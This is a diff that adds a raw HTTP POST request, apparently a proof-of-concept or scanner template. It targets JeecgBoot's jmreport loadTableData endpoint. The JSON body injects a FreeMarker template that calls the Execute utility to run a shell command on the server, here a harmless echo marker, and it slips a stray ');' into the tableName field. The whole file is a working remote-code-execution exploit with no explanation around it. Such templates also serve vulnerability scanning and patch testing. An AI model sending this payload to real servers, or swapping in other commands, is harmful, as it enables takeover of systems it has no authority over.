@@ -1,0 +1,8 @@
+POST /jeecg-boot/jmreport/loadTableData HTTP/1.1
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 174
+Content-Type: application/json;charset=UTF-8
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/116.0
+
+{"dbSource":"","sql":"select '<#assign value=\"freemarker.template.utility.Execute\"?new()>${value(\"echo 8888888888\")}'","tableName":"test_demo);","pageNo":1,"pageSize":10}
